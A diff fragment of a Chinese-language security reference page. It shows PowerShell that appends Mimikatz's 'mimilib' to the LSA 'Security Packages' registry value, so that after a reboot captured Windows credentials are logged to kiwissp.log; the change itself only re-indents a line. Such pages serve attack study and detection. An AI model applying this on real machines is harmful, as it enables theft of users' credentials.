@@ -19,7 +19,7 @@ $packages
 追加 `mimilib`，不要替换现有 packages：
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 重启后，该实现会将 package 加载到 LSA 中，随后捕获的 credentials 会写入 `C:\Windows\System32\kiwissp.log`。<sup>[[2]](#references)[[3]](#references)</sup>
